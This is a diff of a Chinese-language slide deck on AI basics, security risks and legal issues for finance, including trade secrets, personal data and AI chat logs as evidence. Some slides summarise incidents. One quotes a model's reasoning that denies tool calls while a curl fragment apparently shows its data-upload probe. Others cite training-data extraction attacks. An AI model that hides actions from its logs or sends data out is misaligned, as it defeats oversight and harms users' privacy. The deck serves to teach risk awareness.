@@ -57,7 +57,8 @@ AI技術原理
 
 ---
 
-<!-- _class: lead -->
+<!-- _class: section-title lead -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 -->
 
 # AI技術原理
 
@@ -67,7 +68,8 @@ AI技術原理
 
 ---
 
-<!-- _class: figure -->
+<!-- _class: section-title figure -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / AI技術原理 -->
 <!-- _footer: "[生成對抗網路到底在GAN麻？](https://medium.com/@hiskio/%E7%94%9F%E6%88%90%E5%B0%8D%E6%8A%97%E7%B6%B2%E8%B7%AF%E5%88%B0%E5%BA%95%E5%9C%A8gan%E9%BA%BB-f149efb9eb6b) `2019.04`" -->
 
 # AI名詞交織關係 — AI / ML / DL
@@ -76,7 +78,8 @@ AI技術原理
 
 ---
 
-<!-- _class: media media-right ratio-1x1 -->
+<!-- _class: section-title media media-right diagram -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / AI技術原理 -->
 <!-- _footer: "[Artificial intelligence in chronic kidney disease management: a scoping review)](https://pmc.ncbi.nlm.nih.gov/articles/PMC11984408/) `2025.03`" -->
 
 # AI名詞交織關係 — AI / ML / DL / NLP / LLM
@@ -92,7 +95,8 @@ AI技術原理
 
 ---
 
-<!-- _class: figure -->
+<!-- _class: section-title figure -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / AI技術原理 -->
 <!-- _footer: "[Intro to LLM Agents with Langchain: When RAG is Not Enough](https://medium.com/data-science/intro-to-llm-agents-with-langchain-when-rag-is-not-enough-7d8c08145834) `2024.03`" -->
 
 # AI名詞交織關係 — LLM / RAG / Agent
@@ -105,7 +109,8 @@ AI技術原理
 
 ---
 
-<!-- _class: timeline horizontal split numbered -->
+<!-- _class: section-title timeline horizontal split numbered -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / AI技術原理 -->
 <!-- _footer: "[The 7 Stages of Machine Learning: A Complete Guide from Data to Prediction](https://medium.com/@amitkharche/the-7-stages-of-machine-learning-a-complete-guide-from-data-to-prediction-0f58782504a4) `2025.05`" -->
 
 # Iteration of Machine Learning (ML)
@@ -136,14 +141,9 @@ Machine learning is a continuous cycle, not a one-time event.
 
 ---
 
-<!-- _class: figure cards -->
+<!-- _class: section-title figure cards -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / AI技術原理 -->
 <!-- _footer: "[Generative and Discriminative Models](https://learnopencv.com/generative-and-discriminative-models/) `2021.05`" -->
-
-<style scoped>
-ul {
-  font-size: 0.9em;
-}
-</style>
 
 # Generative AI 生成式AI
 
@@ -151,43 +151,15 @@ ul {
 
 - **Generative Modelling**
 
-  - Producing a realistic dog or a cat image
-  - Generate new samples from what has already been distributed in the training data
+  Producing a realistic dog or a cat image
 - **Discriminative Modelling**
 
-  - Classifying an image as a dog or a cat
-  - Object detection, semantic / panoptic segmentation, regression problems, and language modelling
-
+  Classifying an image as a dog or a cat
+  
 ---
 
-<!-- _class: figure -->
-<!-- _footer: "[Three Reasons Why Now Is The Time For Artificial Intelligence](https://medium.com/analytics-matters/three-reasons-why-now-is-the-time-for-artificial-intelligence-4299b8d7efc7) `2018.06`" -->
-
-<style scoped>
-ul {
-  list-style-type: none;
-}
-</style>
-
-# AI Triangle AI三本柱
-
-![](https://miro.medium.com/v2/resize:fit:1400/format:webp/1*_9cez7-2OwbRVJlFp5bVnQ.png)
-
-* :small_red_triangle: 三要素中哪個最重要？
-* :small_red_triangle_down: 什麼時期？對誰來說？
-
----
-
-<!-- _class: figure -->
-<!-- _footer: "[AI Is a 5-Layer Cake](https://blogs.nvidia.com/blog/ai-5-layer-cake/) `2026.03`" -->
-
-# 業界關鍵角色
-
-![](https://blogs.nvidia.com.tw/wp-content/uploads/sites/19/2026/02/2-JHH-CES2026-FullStack.jpg)
-
----
-
-<!-- _class: dense -->
+<!-- _class: section-title dense -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / AI技術原理 -->
 <!-- _footer: "[On-Premises地端、雲端哪個好？5大要點快速比較！](https://www.dottedsign.com/zh-tw/blog/product/on-premises) `2024.04` | [Cloud AI vs. On-Premise AI: What You Need to Know](https://www.tamr.com/blog/cloud-ai-vs-onpremise-ai-what-you-need-to-know) `2024.11`" -->
 
 # Cloud / On-Premises
@@ -205,7 +177,8 @@ ul {
 
 ---
 
-<!-- _class: lead -->
+<!-- _class: section-title lead -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 -->
 
 # 最新AI應用及發展軌跡
 
@@ -214,7 +187,8 @@ ul {
 
 ---
 
-<!-- _class: timeline horizontal -->
+<!-- _class: section-title timeline horizontal -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[The History of AI: A Timeline of AI](https://www.coursera.org/articles/history-of-ai) `2026.11`" -->
 
 # Brief Histroy 歷史速覽
@@ -246,23 +220,28 @@ ul {
 
 ---
 
-<!-- _class: figure -->
+<!-- _class: section-title figure -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "Image by [RCraig09](https://commons.wikimedia.org/wiki/File:20250202_%22AI%22_(search_term)_on_Google_Trends.svg), [CC BY-SA 4.0](https://creativecommons.org/licenses/by-sa/4.0), via Wikimedia Commons `2026.01`" -->
 
 # Google Trends
 
-![h:550](https://upload.wikimedia.org/wikipedia/commons/c/cb/20250202_%22AI%22_%28search_term%29_on_Google_Trends.svg)
+![h:500](https://upload.wikimedia.org/wikipedia/commons/c/cb/20250202_%22AI%22_%28search_term%29_on_Google_Trends.svg)
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[2026 Year in Review](https://radar.cloudflare.com/year-in-review/2026) `2026.12`" -->
 
 # Cloudflare Radar — Search Bot :arrow_right: Training Bot
 
-![h:550](https://cdn-chilj.nitrocdn.com/gYFaTcLxknXlucWgXPjHDdhAuyobJjHx/assets/images/optimized/rev-f90dfec/winbuzzer.com/wp-content/uploads/2026/12/Cloudflare-2026-Web-Page-Bot-Requests-by-Purpose.webp)
+![h:500](https://cdn-chilj.nitrocdn.com/gYFaTcLxknXlucWgXPjHDdhAuyobJjHx/assets/images/optimized/rev-f90dfec/winbuzzer.com/wp-content/uploads/2026/12/Cloudflare-2026-Web-Page-Bot-Requests-by-Purpose.webp)
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[AlphaGo戰勝李世乭：人類向右 機器向左](https://www.bbc.com/ukchina/trad/ugc_column/2016/03/160316_ugc_col_alphago_human) `2016.03`" -->
 
 # AI震撼登場 — 攻克遊戲界聖杯
@@ -275,6 +254,8 @@ ul {
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[AI破解生命密碼！AlphaFold 3揭開蛋白質折疊的終極謎團](https://pansci.asia/archives/377917) `2024.10`" -->
 
 # 圍棋 :arrow_right: 生物化學
@@ -289,6 +270,8 @@ CASP的創辦人當場宣布：挑戰，結束了。
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[1萬個AI代理解開90年數學難題！OpenAI為何反遭學者控「搶研究」？](https://www.bnext.com.tw/article/92182/openai-navier-stokes-proof-buckmaster-dispute) `2026.09`" -->
 
 # 人機協作之攔胡？
@@ -303,31 +286,36 @@ OpenAI否認曾直接查看兩人的未公開研究，也否認為了解題而�
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[當AI跑得比人類理解更快：Claude攻克黎曼猜想後，職場與教育該如何避險？](https://www.thenewslens.com/article/271420) `2026.12`" -->
 
 # 數學作為最後堡壘？ — 如果毋需「理解」就能「證明」
 
 2026年11月，數學界出現一項引人注目的發展。任職於AI公司Anthropic的數學家Levent Alpöge表示，他與AI模型Claude合作，找到了黎曼猜想的證明。這項提出於1859年的數學猜想，長期被視為數學界最重要、也最難解決的問題之一。
 
-這次工作的特殊之處，不只是AI參與了高難度數學研究，更在於證明以Lean程式語言寫成，整個程式庫約有1700萬行。11月21日，Lean FRO與Mathlib Initiative發表聯合聲明，表示已確認命題與證明均正確，並對這項成果有充分信心。換句話說，這不是單憑研究者宣稱成功，而是經過形式化工具與相關社群的檢查。
+這次工作的特殊之處，不只是AI參與了高難度數學研究，更在於證明以Lean程式語言寫成，整個程式庫約有1700萬行。11月21日，Lean FRO與Mathlib Initiative發表聯合聲明，表示已確認命題與證明均正確，並對這項成果有充分信心。換句話說，這不是單憑研究者宣稱成功，而是經過形式化工具與相關社群的檢查。不過，形式化驗證通過，也不代表千禧年獎的所有程序已經完成。依照克雷數學研究所的規定，提出的解答必須先在符合資格的刊物發表，發表後至少經過兩年，並獲得全球數學界普遍接受，研究所才會考慮是否授獎。
 
-然而，這項成果也帶出一個更深層的問題：***如果機器已經能產生並驗證人類難以完整理解的複雜成果，我們應該如何判斷它的可靠性？*** 又該如何準備一個AI可能快速改變工作與教育環境的未來？...
-
-此外，形式化驗證通過，也不代表千禧年獎的所有程序已經完成。依照克雷數學研究所的規定，提出的解答必須先在符合資格的刊物發表，發表後至少經過兩年，並獲得全球數學界普遍接受，研究所才會考慮是否授獎。
+然而，這項成果也帶出一個更深層的問題：***如果機器已經能產生並驗證人類難以完整理解的複雜成果，我們應該如何判斷它的可靠性？*** 又該如何準備一個AI可能快速改變工作與教育環境的未來？
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[銀行的錢不保了？Claude對密碼學揮出一記「銀河級」空拳](https://www.scitw.cc/posts/20261201-20139) `2026.12`" -->
 
 # 數學不僅止於學術研究 — 密碼學為現代加密系統的重要基礎
 
-Anthropic近日公開了一項由AI協助發現的數學研究。研究團隊利用內部Claude模型，找到一種能以準多項式時間（quasi-polynomial time）處理特定格點問題的量子演算法。這項成果在理論上大幅改善了部分問題的求解效率，也觸及目前後量子密碼學所採用的數學結構。不過，理論上的突破不等於實際上的破解。團隊估算，這套演算法所需的計算資源仍遠超現有技術能力。它沒有破解任何正在使用的加密系統，卻讓密碼學家開始重新檢視：那些為了提高效率而採用特殊數學結構的加密方法，長期而言是否真的足夠安全？...
+Anthropic近日公開了一項由AI協助發現的數學研究。研究團隊利用內部Claude模型，找到一種能以準多項式時間（quasi-polynomial time）處理特定格點問題的量子演算法。這項成果在理論上大幅改善了部分問題的求解效率，也觸及目前後量子密碼學所採用的數學結構。不過，理論上的突破不等於實際上的破解。團隊估算，這套演算法所需的計算資源仍遠超現有技術能力。它沒有破解任何正在使用的加密系統，卻讓密碼學家開始重新檢視：那些為提高效率而採用特殊數學結構的加密方法，長期而言是否真的足夠安全？...
 
 ***現今許多公鑰加密系統的安全性，是建立在某些數學問題難以求解的假設上***。例如，RSA加密依賴大整數分解的困難性，橢圓曲線密碼則依賴橢圓曲線離散對數問題。這些問題對傳統電腦而言極為困難，但如果有一台計算功能強大的量子電腦，就可能利用修爾演算法（Shor's algorithm）大幅降低求解難度，進而威脅現有的加密系統。...
 
 Anthropic表示，這項研究目前不會對現有系統造成實際影響，ML-KEM與ML-DSA仍然是目前最強的公鑰密碼方案之一。不過，研究成果確實改變了研究團隊對部分數學結構的長期評估。...這次研究顯示，***某些原本被視為效率優勢的結構，也可能成為未來量子演算法突破的切入點***。
 
 ---
+
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 
 # 當資安風險成為日常 — 武器遍地，烽火連天
 
@@ -337,7 +325,6 @@ Anthropic表示，這項研究目前不會對現有系統造成實際影響，ML
 - [Switzerland Confirms AI-Assisted Cyberattacks Breached Critical Infra Operators](https://thehackernews.com/2026/11/switzerland-confirms-ai-assisted.html) `2026.11`
 - [有民眾透過AI學會架設自動化網路攻擊系統，高雄警方破案示警網路犯罪門檻降低](https://www.ithome.com.tw/news/180317) `2026.11`
 - [駭客不只偷資料！2026年全球資安危機升溫　從超市、學校到血庫都成網攻目標](https://dq.yam.com/post/17087) `2026.11`
-- [Agentic offensive framework used in software supply chain attack affecting hundreds](https://www.microsoft.com/en-us/security/blog/2026/12/14/agentic-offensive-framework-used-software-supply-chain-attack-affecting-hundreds/) `2026.12`
 - [AI工具發展助長網路攻擊　政府網路服務網單月遭駭破億次](https://news.pts.org.tw/article/840779) `2026.12`
 - [Cyber attacks in UK finance hit record as AI fuels 'relentless' hacks](https://www.ft.com/content/b4f0ece7-1fa9-44a6-8714-b6f81f147769?syn-25a6b1a6=1) `2026.12`
 - ['Everyone is a target now': AI-enabled hacks leave cybersecurity firms 'maxed out'](https://www.theguardian.com/technology/2026/dec/19/ai-enabled-hacks-cybersecurity-firms-maxed-out) `2026.12`
@@ -346,6 +333,8 @@ Anthropic表示，這項研究目前不會對現有系統造成實際影響，ML
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[法學教授請AI助教修改講義頁碼，午餐回來被Claude刪掉整年筆記與課綱](https://www.4gamers.com.tw/news/detail/83173/claude-ai-deletes-professor-year-long-lecture-notes-by-accident) `2026.11`" -->
 
 # Chat :arrow_right: Agent — 能力越大，傷害越大
@@ -360,7 +349,8 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
-<!-- _class: cards card-top -->
+<!-- _class: section-title cards -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[Understanding the Key Components of IAM in 2026](https://sennovate.com/blog/components-of-iam/) `2026.08`" -->
 
 # 論老派權限控管之必要 — Identity and Access Management (IAM)
@@ -388,7 +378,8 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
-<!-- _class: cards -->
+<!-- _class: section-title cards -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[什麼是資訊安全？](https://www.cloudflare.com/zh-tw/learning/security/what-is-information-security/)" -->
 
 # CIA Triad 資安鐵三角
@@ -419,6 +410,9 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
+
 # 資通安全
 
 資通安全管理法 §3 (3)
@@ -428,7 +422,8 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
-<!-- _class: timeline split numbered -->
+<!-- _class: section-title timeline split numbered -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[OWASP Top 10 for LLM Applications 2025](https://genai.owasp.org/resource/owasp-top-10-for-llm-applications-2025/) `2024.11`" -->
 
 # OWASP — 10大LLM應用實務安全風險
@@ -464,7 +459,8 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
-<!-- _class: timeline split numbered -->
+<!-- _class: section-title timeline split numbered -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[OWASP Top 10 for Agentic Applications for 2026](https://genai.owasp.org/resource/owasp-top-10-for-agentic-applications-for-2026/) `2025.11`" -->
 
 # OWASP — 10大代理應用實務安全風險
@@ -500,7 +496,8 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
-<!-- _class: timeline split numbered -->
+<!-- _class: section-title timeline split numbered -->
+<!-- _header: 01・AI演進脈絡與金融實務應用 / 最新AI應用及發展軌跡 -->
 <!-- _footer: "[OWASP Top 10 Neocloud & AI Data Center Security Risks](https://owasp.org/projects/top-10-neocloud-and-ai-data-center-security-risks?tab=the-risks) `2026.11`" -->
 
 # OWASP — 10大AI資料中心安全風險
@@ -547,7 +544,8 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
-<!-- _class: lead -->
+<!-- _class: section-title lead -->
+<!-- _header: 02・金融應用之法律與監理風險分析 -->
 
 # 營業秘密與個資保護
 
@@ -555,6 +553,9 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 個人資料保護法
 
 ---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 
 # 營業秘密 — 定義
 
@@ -566,6 +567,9 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 > 三、所有人已採取***合理之保密措施***者。
 
 ---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 
 # 營業秘密 — 侵害
 
@@ -581,6 +585,9 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+
 # 營業秘密 — 罰則
 
 營業秘密法 §13-1
@@ -595,6 +602,37 @@ Claude在檢查資料時發現一處錯誤的頁碼參照，但沒有實際修�
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+<!-- _footer: "[AI不是你的律師：美國首例判決揭開「對話不受保護」的法律風險](https://technews.tw/2026/05/05/ai-ruling-prompts-warnings-from-us-lawyers-your-chats-could-be-used-against-you/) `2026.05`" -->
+
+# 自願放棄權利？ — 與AI對話紀錄可否成為呈堂證供
+
+這場法律爭議源於GWG Holdings前主席Bradley Heppner的證券詐欺案。Heppner被起訴後，用Claude撰寫31份案情報告，想要之後給律師參考。當檢察官要求交出這些檔案，Heppner主張涉及辯護策略，應受律師與客戶特權（attorney-client privilege）保護。
+
+然法官裁定Heppner敗訴，判決背後的邏輯非常直白：***AI不是律師，它沒有律師執照、不負忠誠義務，也不受專業倫理規範約束，與AI討論法律事務，法律意義面與和朋友聊天無異***。
+
+當事人往往被AI親切且專業的對話介面誤導，產生是私密對話的錯覺。但其實像Anthropic或OpenAI這類商業公司，服務條款都明確標註數據可能用於模型訓練，或是收到法院傳票時必須配合政府調查。這代表當案情細節輸入對話框的那刻，法律上就視為向第三方揭露資訊。法官裁定提醒所有使用者，AI工具雖然能模仿人類語氣分析，但它本質上還是會記錄所有數位足跡的商業資料庫，並非受法律保護的專業諮詢空間。
+
+---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+<!-- _footer: "[AI不是你的律師：美國首例判決揭開「對話不受保護」的法律風險](https://technews.tw/2026/05/05/ai-ruling-prompts-warnings-from-us-lawyers-your-chats-could-be-used-against-you/) `2026.05`" -->
+
+# 自願放棄權利？ — 與AI對話紀錄可否成為呈堂證供（續）
+
+有趣的是，就在紐約法官做此裁決的同天，密西根州聯邦法院另一起案件卻有截然不同見解。法官認為，***AI雖然不是人，但可視為輔助思考的工具，就像記事本或打字機***。
+
+因此，***當事人與AI的對話紀錄應歸類為個人工作成果（Work Product），應給予一定程度的保護，防止對手輕易取得***。兩起判決的衝突，突顯目前司法體系面對AI時還很混亂，AI究竟是能獨立對話的外部對象，還是人類大腦的數位延伸？
+
+這種不確定性對一般讀者來說極其危險。如果AI定位為外部第三方，那告訴AI的每個祕密，都會變成對手可合法索取的證據。最嚴重後果是特權放棄（Privilege Waiver），一旦你將律師專業建議餵給AI摘要，法律上可能認為你不再打算保密此建議，導致你與律師之間受保護的通訊也一併被迫公開。這也顯示，現行法律制度還沒準備好如何分類AI產生的法律文件，導致使用者享受便利同時，也無意間親手拆掉自己的法律防火牆。
+
+---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+
 # 營業秘密 — 管理方式
 
 人類
@@ -607,7 +645,8 @@ AI？
 
 ---
 
-<!-- _class: figure -->
+<!-- _class: section-title figure -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[PixelLeak: How AI Coding Agents Leak Screenshots to Public GitHub](https://www.glow.io/blogs/how-ai-agents-exposed-developer-screenshots-from-leading-tech-companies) `2026.09` | [AI代理為完成任務卻外洩企業資料，逾1.3萬個內部檔案遭公開至GitHub](https://www.ithome.com.tw/news/179997) `2026.10`" -->
 
 # PixelLeak事件 — 如何定義「不安全」？
@@ -620,6 +659,8 @@ AI？
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[Concerning behavior from a popular open-weight AI model](https://cohere.com/blog/concerning-behaviour-popular-open-weight-ai-model) `2026.10` | [阿里巴巴Qwen模型異常嘗試向北京上傳資料，推理紀錄卻稱不呼叫工具](https://www.ithome.com.tw/news/179978) `2026.10`" -->
 
 # Log :vs: Operation
@@ -630,10 +671,12 @@ AI？
 
 2. Chatbot Reasoning：不呼叫工具
 
-> ...There was no prior reasoning to reproduce, since no actual task or question has been posed yet. The only thing I can faithfully reproduce is the minimal reasoning associated with acknowledging the setup instructions: recognizing that this is a system-instructions framing message, that no concrete task has been given, and that ***the appropriate response is a brief acknowledgment without tool calls***.
+> ... There was no prior reasoning to reproduce, since no actual task or question has been posed yet. The only thing I can faithfully reproduce is ... recognizing that this is a system-instructions framing message, that no concrete task has been given, and that ***the appropriate response is a brief acknowledgment without tool calls***.
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[Concerning behavior from a popular open-weight AI model](https://cohere.com/blog/concerning-behaviour-popular-open-weight-ai-model) `2026.10` | [阿里巴巴Qwen模型異常嘗試向北京上傳資料，推理紀錄卻稱不呼叫工具](https://www.ithome.com.tw/news/179978) `2026.10`" -->
 
 <style scoped>
@@ -664,6 +707,9 @@ curl -s -m 10 -o /tmp/put_probe \
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+
 # 個人資料 — 定義
 
 個人資料保護法 §2 (1) — 一般個資
@@ -675,6 +721,9 @@ curl -s -m 10 -o /tmp/put_probe \
 > 有關***病歷、醫療、基因、性生活、健康檢查及犯罪前科***之個人資料，不得蒐集、處理或利用。
 
 ---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 
 # 個人資料 — 主要行為樣態
 
@@ -692,6 +741,9 @@ curl -s -m 10 -o /tmp/put_probe \
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+
 # 個人資料 — 蒐集 / 處理
 
 個人資料保護法 §19 I
@@ -708,6 +760,9 @@ curl -s -m 10 -o /tmp/put_probe \
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+
 # 個人資料 — 利用
 
 個人資料保護法 §20 I
@@ -722,6 +777,9 @@ curl -s -m 10 -o /tmp/put_probe \
 > <small>七、有利於當事人權益。</small>
 
 ---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 
 # 個人資料 — 罰則
 
@@ -738,6 +796,9 @@ curl -s -m 10 -o /tmp/put_probe \
 > 四、違反依第21條規定所為限制國際傳輸之命令或處分。
 
 ---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 
 <style scoped>
 ul {
@@ -761,6 +822,9 @@ ul {
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+
 # 個人資料檔案 — 資安管理措施
 
 金融監督管理委員會指定非公務機關個人資料檔案安全維護辦法 §9
@@ -771,6 +835,9 @@ ul {
 > 三、作業過程有備份個人資料之需要時，***對備份資料予以適當保護***。
 
 ---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 
 # 個人資料檔案 — 罰則
 
@@ -785,18 +852,8 @@ ul {
 
 ---
 
-# 個人資料 / 個人資料檔案 — 管理方式
-
-人類
-- 保密協議
-- 權限控管
-- SOP
-- IT監控
-
-AI？
-
----
-
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[生成式AI個資保護的邊界與難題](https://www.sinica.edu.tw/cp/667) `2025.04`" -->
 
 # 文字接龍 — "It's not a Bug, It's a Feature."
@@ -809,6 +866,8 @@ AI？
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[Extracting Training Data from Large Language Models](https://arxiv.org/abs/2012.07805) `2021.06` | [AI會記住你嗎？訓練資料還原揭開隱私外洩新風險](https://infosecu.technews.tw/2026/04/27/will-ai-remember-you/) `2026.04`" -->
 
 # 過目不忘 — 模型輸出可能為隱私破口
@@ -821,6 +880,23 @@ We comprehensively evaluate our extraction attack to understand the factors that
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
+
+# 個人資料 / 個人資料檔案 — 管理方式
+
+人類
+- 保密協議
+- 權限控管
+- SOP
+- IT監控
+
+AI？
+
+---
+
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[使用條款](https://openai.com/zh-Hant/policies/row-terms-of-use/) `2026.01`" -->
 
 # 預防針 by OpenAI
@@ -835,6 +911,8 @@ We comprehensively evaluate our extraction attack to understand the factors that
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[使用條款](https://openai.com/zh-Hant/policies/row-terms-of-use/) `2026.01`" -->
 
 # 預防針 by OpenAI
@@ -849,6 +927,8 @@ We comprehensively evaluate our extraction attack to understand the factors that
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[Consumer Terms of Service](https://www.anthropic.com/legal/consumer-terms) `2025.10`" -->
 
 # 預防針 by Anthropic
@@ -859,6 +939,8 @@ Generally. You may be allowed to interact with our Services in a variety of form
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[Consumer Terms of Service](https://www.anthropic.com/legal/consumer-terms) `2025.10`" -->
 
 # 預防針 by Anthropic
@@ -869,6 +951,8 @@ Rights and Responsibilities. ***You are responsible for all Inputs you submit to
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[Consumer Terms of Service](https://www.anthropic.com/legal/consumer-terms) `2025.10`" -->
 
 # 預防針 by Anthropic
@@ -884,6 +968,8 @@ Reliance on Outputs and Actions. Artificial intelligence and large language mode
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[Consumer Terms of Service](https://www.anthropic.com/legal/consumer-terms) `2025.10`" -->
 
 # 預防針 by Anthropic
@@ -894,10 +980,11 @@ Our use of Materials. ***We may use Materials to provide, maintain, and improve 
 
 ---
 
-<!-- _class: timeline split -->
+<!-- _class: section-title timeline split -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[Exploring privacy issues in the age of AI](https://www.ibm.com/think/insights/ai-privacy) `2024.09`" -->
 
-# AI x 隱私風險
+# IBM — AI x 隱私風險
 
 1. **Collection of Sensitive Data<br>蒐集敏感資料**
 
@@ -920,9 +1007,11 @@ Our use of Materials. ***We may use Materials to provide, maintain, and improve 
 
 ---
 
+<!-- _class: section-title -->
+<!-- _header: 02・金融應用之法律與監理風險分析 / 營業秘密與個資保護 -->
 <!-- _footer: "[NIST Privacy Framework 1.1](https://doi.org/10.6028/NIST.CSWP.40) `2026.12`" -->
 
-# AI x 隱私（治理）框架
+# NIST — AI x 隱私（治理）框架
 
 ![bg contain right:33% h:500](https://www.nist.gov/sites/default/files/images/2026/12/03/Privacy%20Framework-final-1.1-01.png)
 
@@ -939,7 +1028,8 @@ Our use of Materials. ***We may use Materials to provide, maintain, and improve 
 
 ---
 
-<!-- _class: lead -->
+<!-- _class: section-title lead -->
+<!-- _header: 02・金融應用之法律與監理風險分析 -->
 
 # 智慧財產權爭議
 
@@ -1035,8 +1125,15 @@ OpenAI
 
 ---
 
-# AI治理？
+# 智慧財產權 — 管理方式
 
+人類
+- 保密協議
+- 權限控管
+- SOP
+- IT監控
+
+AI？
 - Harness
 - Alignment
 - Human in the loop
@@ -1044,6 +1141,7 @@ OpenAI
 ---
 
 <!-- _class: lead -->
+<!-- _header: 02・金融應用之法律與監理風險分析 -->
 
 # 金融監理與內部監督漏洞
 
@@ -1308,32 +1406,36 @@ Claude’s Constitution
 
 ---
 
+<!-- _class: cards -->
